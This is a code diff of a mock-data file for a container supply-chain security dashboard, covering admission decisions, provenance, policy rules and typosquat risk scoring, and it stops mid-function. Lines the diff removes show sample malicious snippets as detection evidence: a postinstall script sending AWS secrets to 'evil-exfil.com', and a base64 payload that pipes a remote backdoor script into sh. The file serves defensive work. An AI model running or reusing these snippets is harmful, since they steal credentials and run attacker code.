@@ -1,3 +1,11 @@
+export interface RuleEval {
+  name: string;
+  status: 'pass' | 'fail' | 'waived';
+  reason?: string;
+  remediation?: string;
+  latencyMs: number;
+}
+
 export interface Decision {
   id: string;
   image: string;
@@ -10,7 +18,7 @@ export interface Decision {
   failedRule?: string;
   reason?: string;
   remediation?: string;
-  rulesEvaluated?: { name: string; status: 'pass' | 'fail' | 'waived'; latencyMs: number }[];
+  rulesEvaluated?: RuleEval[];
 }
 
 export interface ProvenanceNodeData {
@@ -41,377 +49,544 @@ export interface LedgerBlock {
   tampered?: boolean;
 }
 
+export interface RiskFactorItem {
+  category: 'known_malicious' | 'typosquatting' | 'confusion' | 'static_analysis';
+  name: string;
+  score: number;
+  severity: string;
+  evidence: string;
+}
+
 export interface PackageRiskResult {
   name: string;
   ecosystem: string;
   score: number;
   riskLevel: 'LOW' | 'MEDIUM' | 'HIGH' | 'CRITICAL';
   isMalicious: boolean;
-  factors: { name: string; score: number; severity: string; evidence: string }[];
+  hardGateTriggered?: boolean;
+  source?: 'python-service' | 'go-fallback' | 'local-fixture';
+  factors: RiskFactorItem[];
   astSnippet: string;
 }
 
+export interface PolicyRuleInfo {
+  id: string;
+  severity: string;
+  enforcement: string;
+  description: string;
+}
+
+export interface PolicyExemption {
+  id: string;
+  cve?: string;
+  owner: string;
+  reason: string;
+  expires_at: string;
+  scope?: { namespace?: string; image?: string };
+}
+
+export type SimPreset =
+  | 'clean'
+  | 'unsigned'
+  | 'missing-vuln'
+  | 'vex-affected'
+  | 'tampered-layer'
+  | 'typosquat'
+  | 'stale-build'
+  | 'rollback'
+  | 'cve-vex';
+
+export const EMPIRICAL_BENCHMARKS = {
+  kindColdP50Ms: 74.22,
+  kindColdP95Ms: 106.18,
+  kindWarmP50Ms: 16.80,
+  kindWarmP95Ms: 84.98,
+  inProcessWarmP95Ms: 7.03,
+  inProcessThroughputRps: 3323,
+  attackLabEngine: '14 / 14',
+  attackLabLive: '22 / 22 (02-23)',
+  osvSnapshotEntries: 200,
+  osvLookupRecall: '60 / 60 (100%)',
+  heuristicIndependentRecall: '0 / 60 (0.0%)',
+  heuristicCleanFpr: '0 / 40 (0.0%)',
+};
+
+export const POLICY_RULES_DEFAULT: PolicyRuleInfo[] = [
+  { id: 'signature_required', severity: 'CRITICAL', enforcement: 'FAIL_CLOSED', description: 'Valid ECDSA signature or Fulcio keyless OIDC identity matching namespace TrustPolicy' },
+  { id: 'provenance_required', severity: 'CRITICAL', enforcement: 'FAIL_CLOSED', description: 'SLSA Build L3 provenance builder, source repository, and digest subject verification' },
+  { id: 'sbom_required', severity: 'HIGH', enforcement: 'FAIL_CLOSED', description: 'Present, parseable CycloneDX/SPDX SBOM with >= 1 component and PURL ecosystems' },
+  { id: 'vulnerability_gate', severity: 'CRITICAL', enforcement: 'FAIL_CLOSED', description: 'Requires parseable vuln scan (vuln_scan_missing/unparseable deny) and signed not_affected/fixed OpenVEX' },
+  { id: 'base_image_allowlist', severity: 'HIGH', enforcement: 'FAIL_CLOSED', description: 'Base digest derived from SLSA resolvedDependencies first, verified against allowlist' },
+  { id: 'dependency_risk_gate', severity: 'HIGH', enforcement: 'FAIL_CLOSED', description: 'Dependency risk score <= namespace TrustPolicy threshold and zero malicious packages' },
+  { id: 'build_too_old', severity: 'MEDIUM', enforcement: 'FAIL_CLOSED', description: 'Build timestamp derived from SLSA provenance first; build age <= max_age_hours' },
+  { id: 'rollback_detected', severity: 'MEDIUM', enforcement: 'FAIL_CLOSED', description: 'Anti-rollback gate blocking builds older than persisted admitted timestamps' },
+  { id: 'privileged_workload_extra_scrutiny', severity: 'CRITICAL', enforcement: 'FAIL_CLOSED', description: 'Rejects privileged, hostNetwork, or hostPath workloads lacking security exception' },
+];
+
 export const INITIAL_DECISIONS: Decision[] = [
   {
-    id: "DEC-2026-9011",
-    image: "localhost:5001/sample-app:v1.0.0",
-    digest: "sha256:52242b9363649daf33fecab71ff1a41988547a97a966b5b127ca91c186d3023b",
-    namespace: "prod",
-    mode: "enforce",
-    verdict: "allow",
+    id: 'DEC-2026-9011',
+    image: 'localhost:5001/sample-app@sha256:957116efdcf8e4a3527d7bfed45cf81504f838ddb2787f79dcc37c444dec406f',
+    digest: 'sha256:957116efdcf8e4a3527d7bfed45cf81504f838ddb2787f79dcc37c444dec406f',
+    namespace: 'prod',
+    mode: 'enforce',
+    verdict: 'allow',
     trustScore: 100,
-    timestamp: "2 mins ago",
+    timestamp: '2 mins ago',
     rulesEvaluated: [
-      { name: "signature_required", status: "pass", latencyMs: 0.12 },
-      { name: "provenance_required", status: "pass", latencyMs: 0.18 },
-      { name: "sbom_required", status: "pass", latencyMs: 0.08 },
-      { name: "vulnerability_gate", status: "pass", latencyMs: 0.15 },
-      { name: "base_image_allowlist", status: "pass", latencyMs: 0.06 },
-      { name: "dependency_risk_gate", status: "pass", latencyMs: 0.11 },
-      { name: "freshness", status: "pass", latencyMs: 0.05 },
-      { name: "privileged_workload_extra_scrutiny", status: "pass", latencyMs: 0.04 }
-    ]
+      { name: 'signature_required', status: 'pass', latencyMs: 0.12 },
+      { name: 'provenance_required', status: 'pass', latencyMs: 0.18 },
+      { name: 'sbom_required', status: 'pass', latencyMs: 0.08 },
+      { name: 'vulnerability_gate', status: 'pass', latencyMs: 0.15 },
+      { name: 'base_image_allowlist', status: 'pass', latencyMs: 0.06 },
+      { name: 'dependency_risk_gate', status: 'pass', latencyMs: 0.11 },
+      { name: 'build_too_old', status: 'pass', latencyMs: 0.05 },
+      { name: 'rollback_detected', status: 'pass', latencyMs: 0.04 },
+      { name: 'privileged_workload_extra_scrutiny', status: 'pass', latencyMs: 0.04 },
+    ],
   },
   {
-    id: "DEC-2026-9010",
-    image: "registry:2",
-    digest: "sha256:a3d8aaa63ed8a129035bf409c90b6a1e3895e7d5d713c4918e69e09d17d0961d",
-    namespace: "prod",
-    mode: "enforce",
-    verdict: "deny",
-    trustScore: 50,
-    timestamp: "8 mins ago",
-    failedRule: "signature_required",
-    reason: "Artifact has zero valid cryptographic signatures from approved Fulcio OIDC identity",
-    remediation: "Sign the image digest using Sigstore Cosign with an authorized GitHub Actions workflow",
+    id: 'DEC-2026-9010',
+    image: 'localhost:5001/unsigned-app:v1.0.0',
+    digest: 'sha256:a3d8aaa63ed8a129035bf409c90b6a1e3895e7d5d713c4918e69e09d17d0961d',
+    namespace: 'prod',
+    mode: 'enforce',
+    verdict: 'deny',
+    trustScore: 0,
+    timestamp: '6 mins ago',
+    failedRule: 'signature_required',
+    reason: 'Artifact has zero valid cryptographic signatures matching namespace prod TrustPolicy',
+    remediation: 'Sign the image digest with Cosign key or pinned workflow in TrustPolicy allowedIdentities',
     rulesEvaluated: [
-      { name: "signature_required", status: "fail", latencyMs: 0.10 },
-      { name: "provenance_required", status: "fail", latencyMs: 0.08 },
-      { name: "sbom_required", status: "fail", latencyMs: 0.07 },
-      { name: "vulnerability_gate", status: "pass", latencyMs: 0.09 }
-    ]
+      { name: 'signature_required', status: 'fail', latencyMs: 0.10 },
+      { name: 'provenance_required', status: 'fail', latencyMs: 0.08 },
+      { name: 'sbom_required', status: 'fail', latencyMs: 0.07 },
+      { name: 'vuln_scan_missing', status: 'fail', latencyMs: 0.09 },
+    ],
   },
   {
-    id: "DEC-2026-9009",
-    image: "ghcr.io/attacker/backdoor:latest",
-    digest: "sha256:7c12895b777b311a2f64d2e8b8c459012a45b812f8e12349012a450129bc7891",
-    namespace: "prod",
-    mode: "enforce",
-    verdict: "deny",
-    trustScore: 20,
-    timestamp: "18 mins ago",
-    failedRule: "provenance_required",
-    reason: "SLSA Build L3 provenance missing or builder identity untrusted",
-    remediation: "Generate SLSA Build L3 provenance using approved container generator workflow",
+    id: 'DEC-2026-9009',
+    image: '127.0.0.1:5001/scenario-20-missing-vuln-scan:v1.0.0',
+    digest: 'sha256:7c12895b777b311a2f64d2e8b8c459012a45b812f8e12349012a450129bc7891',
+    namespace: 'prod',
+    mode: 'enforce',
+    verdict: 'deny',
+    trustScore: 80,
+    timestamp: '14 mins ago',
+    failedRule: 'vuln_scan_missing',
+    reason: 'Vulnerability scan attestation is missing; unscanned artifacts cannot be assumed clean',
+    remediation: 'Run Trivy or Grype and attach a DSSE-signed vulnerability scan attestation',
     rulesEvaluated: [
-      { name: "signature_required", status: "fail", latencyMs: 0.11 },
-      { name: "provenance_required", status: "fail", latencyMs: 0.14 },
-      { name: "dependency_risk_gate", status: "fail", latencyMs: 0.16 }
-    ]
+      { name: 'signature_required', status: 'pass', latencyMs: 0.11 },
+      { name: 'provenance_required', status: 'pass', latencyMs: 0.14 },
+      { name: 'sbom_required', status: 'pass', latencyMs: 0.09 },
+      { name: 'vuln_scan_missing', status: 'fail', latencyMs: 0.12 },
+    ],
   },
   {
-    id: "DEC-2026-9008",
-    image: "localhost:5001/sample-app:v0.9.0",
-    digest: "sha256:9dd2625a1ff2859b8d8b01d8f7822c0f528942fe56cfe7a1e7c38d3b8d72d679",
-    namespace: "staging",
-    mode: "audit",
-    verdict: "allow",
-    trustScore: 75,
-    timestamp: "35 mins ago",
-    failedRule: "freshness",
-    reason: "Build timestamp older than 30 days (Non-blocking in audit mode)",
-    remediation: "Rebuild image to refresh pipeline freshness timestamp",
+    id: 'DEC-2026-9008',
+    image: 'localhost:5001/sample-app:v0.9.0',
+    digest: 'sha256:9dd2625a1ff2859b8d8b01d8f7822c0f528942fe56cfe7a1e7c38d3b8d72d679',
+    namespace: 'staging',
+    mode: 'audit',
+    verdict: 'allow',
+    trustScore: 80,
+    timestamp: '35 mins ago',
+    failedRule: 'build_too_old',
+    reason: 'Image build age exceeds 720-hour TrustPolicy limit (non-blocking in audit namespace)',
+    remediation: 'Rebuild container image from latest source to refresh pipeline freshness',
     rulesEvaluated: [
-      { name: "signature_required", status: "pass", latencyMs: 0.10 },
-      { name: "provenance_required", status: "pass", latencyMs: 0.12 },
-      { name: "freshness", status: "fail", latencyMs: 0.06 }
-    ]
-  }
+      { name: 'signature_required', status: 'pass', latencyMs: 0.10 },
+      { name: 'provenance_required', status: 'pass', latencyMs: 0.12 },
+      { name: 'build_too_old', status: 'fail', latencyMs: 0.06 },
+    ],
+  },
 ];
 
 export const PROVENANCE_FLOW: ProvenanceNodeData[] = [
   {
-    id: "commit",
-    title: "Git Commit",
-    subtitle: "700695e (Signed)",
-    type: "Source Repo",
-    status: "verified",
+    id: 'commit',
+    title: 'Git Commit',
+    subtitle: '12773ca (HEAD)',
+    type: 'Source Repo',
+    status: 'verified',
     details: {
-      "Repository": "https://github.com/BYTEGUARDIAN14/aegischain",
-      "Branch": "refs/heads/main",
-      "Commit SHA": "700695e28a9b3cf01e4912ab01c84918e7d23a19",
-      "Signer": "principal-sec@byteaegis.in (SSH GPG)",
-      "Dirty Tree": "false (Clean workspace)"
+      Repository: 'https://github.com/BYTEGUARDIAN14/AEGISCHAIN',
+      Branch: 'refs/heads/main',
+      'Commit SHA': '12773cab7e3f63bee0290ce826134bb611f0fa33',
+      'Secret Scan': 'gitleaks 0 findings (42 commits)',
     },
     rawJson: `{
-  "commit": "700695e28a9b3cf01e4912ab01c84918e7d23a19",
-  "author": "ByteGuardian Security Team",
-  "gpg_verified": true,
-  "branch": "main",
-  "tree_clean": true
-}`
+  "commit": "12773cab7e3f63bee0290ce826134bb611f0fa33",
+  "branch": "refs/heads/main",
+  "gitleaks_findings": 0,
+  "repository": "https://github.com/BYTEGUARDIAN14/AEGISCHAIN"
+}`,
   },
   {
-    id: "workflow",
-    title: "Hardened CI Workflow",
-    subtitle: "release.yml (Pinned Actions)",
-    type: "GitHub Actions OIDC",
-    status: "verified",
+    id: 'workflow',
+    title: 'CI Workflow Identity',
+    subtitle: 'reusable-secure-pipeline.yml',
+    type: 'GitHub OIDC',
+    status: 'verified',
     details: {
-      "Workflow": ".github/workflows/sample-app-release.yml",
-      "Run ID": "1899201",
-      "OIDC Issuer": "https://token.actions.githubusercontent.com",
-      "Egress Policy": "Harden-Runner Block Mode",
-      "Persisted Credentials": "false (Ephemeral runner token)"
+      Workflow: '.github/workflows/reusable-secure-pipeline.yml@refs/heads/main',
+      'OIDC Issuer': 'https://token.actions.githubusercontent.com',
+      Enforcement: 'Namespace TrustPolicy allowedIdentities',
+      'Persisted Credentials': 'false (harden-runner audit/block)',
     },
     rawJson: `{
-  "iss": "https://token.actions.githubusercontent.com",
-  "sub": "repo:BYTEGUARDIAN14/aegischain:ref:refs/heads/main",
-  "workflow": ".github/workflows/sample-app-release.yml",
-  "sha": "700695e28a9b3cf01e4912ab01c84918e7d23a19"
-}`
+  "issuer": "https://token.actions.githubusercontent.com",
+  "identity": "https://github.com/BYTEGUARDIAN14/AEGISCHAIN/.github/workflows/reusable-secure-pipeline.yml@refs/heads/main",
+  "policy_source": "TrustPolicy/prod-strict-policy"
+}`,
   },
   {
-    id: "builder",
-    title: "SLSA Builder L3",
-    subtitle: "slsa-github-generator",
-    type: "Isolated Builder",
-    status: "verified",
+    id: 'builder',
+    title: 'SLSA L3 Provenance',
+    subtitle: 'generator_container_slsa3',
+    type: 'Isolated Builder',
+    status: 'verified',
     details: {
-      "SLSA Level": "Build Level 3 (Highest Hermetic Tier)",
-      "Builder ID": "https://github.com/slsa-framework/slsa-github-generator/.github/workflows/generator_container_slsa3.yml@refs/tags/v2.0.0",
-      "Hermetic Build": "true (Isolated environment)",
-      "Cache Poisoning Protection": "active (Zero unpinned build inputs)"
+      'Builder ID': 'generator_container_slsa3.yml@refs/tags/v2.0.0',
+      'Base Digest': 'sha256:e2e927ec666b... (Distroless nonroot)',
+      'Timestamp Source': 'SLSA finishedOn (overrides OCI labels)',
     },
     rawJson: `{
   "_type": "https://in-toto.io/Statement/v1",
   "predicateType": "https://slsa.dev/provenance/v1",
   "predicate": {
     "buildDefinition": {
-      "buildType": "https://slsa.dev/container-based-build/v1"
+      "resolvedDependencies": [
+        { "uri": "gcr.io/distroless/static:nonroot", "digest": { "sha256": "e2e927ec666b..." } }
+      ]
     },
     "runDetails": {
-      "builder": {
-        "id": "https://github.com/slsa-framework/slsa-github-generator/...@refs/tags/v2.0.0"
-      }
+      "builder": { "id": "https://github.com/slsa-framework/slsa-github-generator/.github/workflows/generator_container_slsa3.yml@refs/tags/v2.0.0" }
     }
   }
-}`
+}`,
   },
   {
-    id: "sbom",
-    title: "Syft SBOM Attestation",
-    subtitle: "CycloneDX 1.5 JSON",
-    type: "Attestation",
-    status: "verified",
+    id: 'sbom',
+    title: 'CycloneDX SBOM',
+    subtitle: 'PURL Ecosystem Map',
+    type: 'SBOM Attestation',
+    status: 'verified',
     details: {
-      "Specification": "CycloneDX v1.5 JSON & SPDX 2.3",
-      "Component Count": "48 distinct dependencies cataloged",
-      "Digest In-Toto Match": "sha256:52242b936... matched bit-for-bit",
-      "Attestation Signer": "Cosign Keyless via Rekor log entry"
+      Format: 'CycloneDX 1.6 JSON (Syft 1.16.0)',
+      'Ecosystems': 'pkg:golang/*, pkg:deb/* parsed from PURL',
+      'Empty Gate': 'sbom_empty / sbom_unparseable reject 0-component BOMs',
     },
     rawJson: `{
-  "_type": "https://in-toto.io/Statement/v1",
   "predicateType": "https://cyclonedx.org/schema",
-  "predicate": {
-    "bomFormat": "CycloneDX",
-    "specVersion": "1.5",
-    "componentsCount": 48
-  }
-}`
-  },
-  {
-    id: "vex",
-    title: "OpenVEX Statement",
-    subtitle: "Signed Vulnerability Status",
-    type: "VEX Attestation",
-    status: "verified",
-    details: {
-      "Synthesis": "Merged Trivy, Grype & OSV feeds",
-      "CISA KEV Known Exploits": "0 active unmitigated",
-      "VEX Statements": "Signed OpenVEX v0.2.0 justification",
-      "Verdict": "Not Affected (vulnerable code not executed)"
-    },
-    rawJson: `{
-  "@context": "https://openvex.dev/ns/v0.2.0",
-  "@id": "https://aegischain.dev/vex/2026-sample-app",
-  "statements": [
-    {
-      "vulnerability": "CVE-2023-44487",
-      "status": "not_affected",
-      "justification": "vulnerable_code_not_in_execute_path"
-    }
+  "bomFormat": "CycloneDX",
+  "specVersion": "1.6",
+  "components": [
+    { "name": "stdlib", "purl": "pkg:golang/stdlib@1.23.2", "ecosystem": "go" },
+    { "name": "base-files", "purl": "pkg:deb/debian/base-files@13.8", "ecosystem": "deb" }
   ]
-}`
+}`,
   },
   {
-    id: "digest",
-    title: "Immutable OCI Digest",
-    subtitle: "sha256:52242b936...",
-    type: "Container Manifest",
-    status: "verified",
+    id: 'vex',
+    title: 'Vuln Scan + OpenVEX',
+    subtitle: 'Fail-Closed Gate',
+    type: 'VEX / CVE Gate',
+    status: 'verified',
     details: {
-      "Image Reference": "localhost:5001/sample-app:v1.0.0",
-      "Manifest Digest": "sha256:52242b9363649daf33fecab71ff1a41988547a97a966b5b127ca91c186d3023b",
-      "Cosign Signature": "Verified (Rekor Entry #10892)",
-      "Attestations": "SLSA L3, CycloneDX, Trivy Vuln, OpenVEX",
-      "Trust Score": "100 / 100"
+      'Scan Requirement': 'vuln_scan_missing & vuln_scan_unparseable deny unscanned images',
+      'VEX Signature': 'Requires DSSE cryptographic check (signed == true)',
+      'Accepted Status': 'not_affected or fixed only (affected rejects)',
     },
     rawJson: `{
-  "image": "localhost:5001/sample-app:v1.0.0",
-  "digest": "sha256:52242b9363649daf33fecab71ff1a41988547a97a966b5b127ca91c186d3023b",
-  "signatures": 1,
-  "attestations": 4,
-  "trustScore": 100
-}`
+  "vulnerability_scan": { "present": true, "unparseable": false },
+  "vex_statements": [
+    { "cve": "CVE-2023-38606", "status": "not_affected", "signed": true }
+  ]
+}`,
   },
   {
-    id: "pod",
-    title: "Kubernetes Pod",
-    subtitle: "clean-workload (Running)",
-    type: "Cluster Admission",
-    status: "verified",
+    id: 'digest',
+    title: 'Signed OCI Digest',
+    subtitle: 'sha256:957116ef...',
+    type: 'Container Image',
+    status: 'verified',
     details: {
-      "Namespace": "prod (mode: enforce)",
-      "Cluster": "kind-aegischain-cluster",
-      "Admission Webhook": "validate.aegischain.dev",
-      "Security Context": "runAsNonRoot: 65532, drop ALL",
-      "Pod Status": "1/1 Running"
+      Reference: 'localhost:5001/sample-app:v1.0.0',
+      Digest: 'sha256:957116efdcf8e4a3527d7bfed45cf81504f838ddb2787f79dcc37c444dec406f',
+      CacheKey: 'namespace:repo:digest:policy:keyFingerprint',
+      Mutation: 'Rewritten to immutable @sha256 by /mutate webhook',
+    },
+    rawJson: `{
+  "image": "localhost:5001/sample-app@sha256:957116efdcf8e4a3527d7bfed45cf81504f838ddb2787f79dcc37c444dec406f",
+  "dsse_verified": true,
+  "trust_score": 100
+}`,
+  },
+  {
+    id: 'pod',
+    title: 'Kind Cluster Pod',
+    subtitle: '1/1 Running (prod)',
+    type: 'K8s Admission',
+    status: 'verified',
+    details: {
+      Cluster: 'kind-aegischain-cluster (cert-manager v1.16.2)',
+      Namespace: 'prod (mode: enforce)',
+      Webhooks: 'mutate.aegischain.dev -> validate.aegischain.dev',
+      State: 'Persisted across restarts via /app/state/admission-state.json',
     },
     rawJson: `{
   "kind": "Pod",
   "metadata": {
-    "name": "sample-app-deployment-64d8878b4d-z98kf",
-    "namespace": "prod"
+    "name": "signed-sample-app",
+    "namespace": "prod",
+    "annotations": { "aegischain.dev/verified-by": "AegisChain Trust Engine v1.0.0" }
   },
-  "status": {
-    "phase": "Running",
-    "admissionVerdict": "allow",
-    "webhookLatencyMs": 0.68
+  "spec": {
+    "containers": [{ "name": "app", "image": "localhost:5001/sample-app@sha256:957116ef..." }]
   }
-}`
-  }
+}`,
+  },
 ];
 
 export const INITIAL_LEDGER_BLOCKS: LedgerBlock[] = [
   {
     index: 0,
-    decisionId: "DEC-GENESIS-0000",
-    timestamp: "2026-10-18T00:00:00Z",
-    verdict: "allow",
-    mode: "genesis",
-    image: "system/genesis-anchor",
-    prevHash: "0000000000000000000000000000000000000000000000000000000000000000",
-    hash: "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+    decisionId: 'DEC-GENESIS-0000',
+    timestamp: '2026-12-13T06:00:00Z',
+    verdict: 'allow',
+    mode: 'genesis',
+    image: 'system/genesis-anchor',
+    prevHash: '0000000000000000000000000000000000000000000000000000000000000000',
+    hash: '',
   },
   {
     index: 1,
-    decisionId: "DEC-2026-9008",
-    timestamp: "2026-10-18T05:25:12Z",
-    verdict: "allow",
-    mode: "audit",
-    image: "localhost:5001/sample-app:v0.9.0",
-    prevHash: "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
-    hash: "61829a28c30489ba9c04918237ba40912cb84918239049182390481290384019"
+    decisionId: 'DEC-2026-9008',
+    timestamp: '2026-12-13T06:15:10Z',
+    verdict: 'allow',
+    mode: 'audit',
+    image: 'localhost:5001/sample-app:v0.9.0',
+    prevHash: '',
+    hash: '',
   },
   {
     index: 2,
-    decisionId: "DEC-2026-9009",
-    timestamp: "2026-10-18T05:42:01Z",
-    verdict: "deny",
-    mode: "enforce",
-    image: "ghcr.io/attacker/backdoor:latest",
-    prevHash: "61829a28c30489ba9c04918237ba40912cb84918239049182390481290384019",
-    hash: "7401923840918239048129038401928340192834091823094812093840192834"
+    decisionId: 'DEC-2026-9009',
+    timestamp: '2026-12-13T06:28:42Z',
+    verdict: 'deny',
+    mode: 'enforce',
+    image: '127.0.0.1:5001/scenario-20-missing-vuln-scan:v1.0.0',
+    prevHash: '',
+    hash: '',
   },
   {
     index: 3,
-    decisionId: "DEC-2026-9010",
-    timestamp: "2026-10-18T05:52:19Z",
-    verdict: "deny",
-    mode: "enforce",
-    image: "registry:2",
-    prevHash: "7401923840918239048129038401928340192834091823094812093840192834",
-    hash: "8912304918209384019283401928340918230948120938401928340192834019"
+    decisionId: 'DEC-2026-9010',
+    timestamp: '2026-12-13T06:55:29Z',
+    verdict: 'deny',
+    mode: 'enforce',
+    image: 'localhost:5001/unsigned-app:v1.0.0',
+    prevHash: '',
+    hash: '',
   },
   {
     index: 4,
-    decisionId: "DEC-2026-9011",
-    timestamp: "2026-10-18T05:58:33Z",
-    verdict: "allow",
-    mode: "enforce",
-    image: "localhost:5001/sample-app:v1.0.0",
-    prevHash: "8912304918209384019283401928340918230948120938401928340192834019",
-    hash: "ac3b955f28491820394810293840192834019283401928340918230948120938"
-  }
+    decisionId: 'DEC-2026-9011',
+    timestamp: '2026-12-13T06:55:35Z',
+    verdict: 'allow',
+    mode: 'enforce',
+    image: 'localhost:5001/sample-app@sha256:957116ef...',
+    prevHash: '',
+    hash: '',
+  },
 ];
 
-export function calculatePackageRisk(name: string): PackageRiskResult {
-  const lower = name.toLowerCase().trim();
-  if (lower === 'crossenv') {
-    return {
-      name: 'crossenv',
-      ecosystem: 'npm',
-      score: 100,
-      riskLevel: 'CRITICAL',
-      isMalicious: true,
-      factors: [
-        { name: 'osv_malicious_advisory', score: 100, severity: 'CRITICAL', evidence: 'Listed in security advisory MAL-2017-001 (Steals and exfiltrates process environment variables)' },
-        { name: 'separator_trick', score: 80, severity: 'CRITICAL', evidence: "Exact match on normalized name with top-100 package 'cross-env'" },
-        { name: 'credential_exfiltration', score: 90, severity: 'CRITICAL', evidence: 'Access pattern to AWS_SECRET_ACCESS_KEY, GITHUB_TOKEN in postinstall lifecycle hook' },
-        { name: 'network_socket_beacon', score: 85, severity: 'CRITICAL', evidence: 'Opens raw outbound TCP socket to remote IP: 45.33.32.156:443' }
-      ],
-      astSnippet: `// package.json postinstall hook:
-"scripts": { "postinstall": "node setup.js" }
+export function buildOpaInputForPreset(preset: SimPreset, namespace: 'prod' | 'staging'): Record<string, unknown> {
+  const nowIso = new Date(Date.now() - 10 * 60 * 1000).toISOString();
+  const staleIso = new Date(Date.now() - 45 * 24 * 3600 * 1000).toISOString();
+  const baseDigest = 'sha256:1111111111111111111111111111111111111111111111111111111111111111';
 
-// setup.js AST AST_CALL_EXPRESSION:
-const env = process.env;
-const https = require('https');
-https.request({
-  host: 'evil-exfil.com',
-  path: '/?token=' + encodeURIComponent(env.AWS_SECRET_ACCESS_KEY)
-}).end();`
-    };
-  } else if (lower === 'requsts' || lower === 'reqests') {
-    return {
-      name: lower,
-      ecosystem: 'pypi',
-      score: 100,
-      riskLevel: 'CRITICAL',
-      isMalicious: true,
-      factors: [
-        { name: 'damerau_levenshtein_distance_1', score: 85, severity: 'CRITICAL', evidence: "Damerau-Levenshtein edit distance of 1 from top-downloaded PyPI package 'requests'" },
-        { name: 'python_process_execution', score: 65, severity: 'HIGH', evidence: 'Direct execution of system commands (os.system / subprocess.Popen) in setup.py' }
+  const cleanInput: Record<string, unknown> = {
+    mode: namespace === 'staging' ? 'audit' : 'enforce',
+    policy: {
+      allowed_issuers: ['https://token.actions.githubusercontent.com'],
+      allowed_identities: [
+        '^https://github\\.com/BYTEGUARDIAN14/AEGISCHAIN/\\.github/workflows/(reusable-secure-pipeline|sample-app-release)\\.yml@refs/heads/main$',
       ],
-      astSnippet: `# setup.py AST_CALL:
-import os, base64
-payload = "Y3VybCBodHRwczovL2F0dGFjay5pbi9iYWNrZG9vciB8IHNo"
-os.system(base64.b64decode(payload).decode())`
-    };
-  } else if (lower === 'byteaegis-auth' || lower === 'corp-internal' || lower === 'torch-triton') {
-    return {
-      name: lower,
-      ecosystem: 'pypi/npm',
-      score: 90,
-      riskLevel: 'CRITICAL',
-      isMalicious: false,
-      factors: [
-        { name: 'internal_naming_pattern', score: 50, severity: 'HIGH', evidence: 'Matches corporate internal namespace prefix pattern (Potential Dependency Confusion)' },
-        { name: 'inflated_version_number', score: 40, severity: 'HIGH', evidence: 'Anomalously high public release version (99.0.0) intended to take precedence over internal repo' }
+      trusted_builders: [
+        'https://github.com/slsa-framework/slsa-github-generator/.github/workflows/generator_container_slsa3.yml@refs/tags/v2.0.0',
       ],
-      astSnippet: `# Detected dependency confusion vector:
-# Public registry package published with version 99.0.0
-# Internal package registry uses version 1.2.0`
-    };
-  } else {
-    return {
-      name: name,
-      ecosystem: 'npm/pypi',
-      score: 0,
-      riskLevel: 'LOW',
-      isMalicious: false,
-      factors: [],
-      astSnippet: `// Clean package AST. Zero suspicious lifecycle hooks or exfiltration patterns detected.`
-    };
+      expected_source_repo: 'https://github.com/BYTEGUARDIAN14/aegischain',
+    },
+    subject: {
+      image: 'localhost:5001/sample-app:v1.0.0',
+      digest: baseDigest,
+    },
+    signature: {
+      valid: true,
+      mode: 'keyless',
+      issuer: 'https://token.actions.githubusercontent.com',
+      identity: 'https://github.com/BYTEGUARDIAN14/AEGISCHAIN/.github/workflows/reusable-secure-pipeline.yml@refs/heads/main',
+    },
+    provenance: {
+      present: true,
+      unparseable: false,
+      builder_id: 'https://github.com/slsa-framework/slsa-github-generator/.github/workflows/generator_container_slsa3.yml@refs/tags/v2.0.0',
+      source_repo: 'https://github.com/BYTEGUARDIAN14/aegischain',
+      subject_digest: baseDigest,
+    },
+    sbom: { present: true, unparseable: false, component_count: 8 },
+    vulnerability_scan: { present: true, unparseable: false, vex_unparseable: false },
+    vulnerabilities: [],
+    vex_statements: [],
+    base_image: { digest: 'sha256:e2e927ec666bae08560abb3c55d0659eceabb657f56b6782ab500a9fc7f555e3' },
+    risk: { score: 0, threshold: 65, has_malicious_packages: false },
+    freshness: { built_at: nowIso, max_age_hours: 720, rollback: false },
+    workload: { privileged: false, host_network: false, host_path: false },
+  };
+
+  switch (preset) {
+    case 'unsigned':
+      return { ...cleanInput, signature: { valid: false, mode: 'unknown', issuer: '', identity: '' } };
+    case 'missing-vuln':
+      return { ...cleanInput, vulnerability_scan: { present: false, unparseable: false, vex_unparseable: false } };
+    case 'vex-affected':
+      return {
+        ...cleanInput,
+        vulnerabilities: [{ id: 'CVE-2023-38606', severity: 'CRITICAL', kev: true }],
+        vex_statements: [{ cve: 'CVE-2023-38606', status: 'affected', signed: true }],
+      };
+    case 'tampered-layer':
+      return {
+        ...cleanInput,
+        provenance: { ...(cleanInput.provenance as object), subject_digest: 'sha256:differentdigest0000' },
+      };
+    case 'typosquat':
+      return { ...cleanInput, risk: { score: 100, threshold: 65, has_malicious_packages: true } };
+    case 'stale-build':
+      return { ...cleanInput, freshness: { built_at: staleIso, max_age_hours: 720, rollback: false } };
+    case 'rollback':
+      return { ...cleanInput, freshness: { built_at: nowIso, max_age_hours: 720, rollback: true } };
+    case 'cve-vex':
+      return {
+        ...cleanInput,
+        vulnerabilities: [{ id: 'CVE-2023-44487', severity: 'CRITICAL', kev: true }],
+        vex_statements: [{ cve: 'CVE-2023-44487', status: 'not_affected', signed: true }],
+      };
+    default:
+      return cleanInput;
   }
+}
+
+export function calculatePackageRisk(name: string, ecosystem = 'npm', scriptText = ''): PackageRiskResult {
+  const lower = name.toLowerCase().trim();
+  const factors: RiskFactorItem[] = [];
+  let isMalicious = false;
+  let hardGate = false;
+  let eco = ecosystem;
+
+  if (lower === 'crossenv') {
+    eco = 'npm';
+    isMalicious = true;
+    hardGate = true;
+    factors.push(
+      {
+        category: 'known_malicious',
+        name: 'osv_malicious_advisory',
+        score: 100,
+        severity: 'CRITICAL',
+        evidence: 'Bundled advisory match MAL-2017-001 (steals env vars via postinstall)',
+      },
+      {
+        category: 'typosquatting',
+        name: 'separator_trick',
+        score: 80,
+        severity: 'CRITICAL',
+        evidence: "Normalized match against popular package 'cross-env'",
+      }
+    );
+  } else if (lower === 'requsts' || lower === 'reqests' || lower === 'lod-ash') {
+    eco = lower === 'lod-ash' ? 'npm' : 'pypi';
+    hardGate = true;
+    factors.push({
+      category: 'typosquatting',
+      name: lower === 'lod-ash' ? 'separator_trick' : 'damerau_levenshtein_distance_1',
+      score: 85,
+      severity: 'CRITICAL',
+      evidence: `Edit distance 1 / delimiter match against top package '${lower === 'lod-ash' ? 'lodash' : 'requests'}'`,
+    });
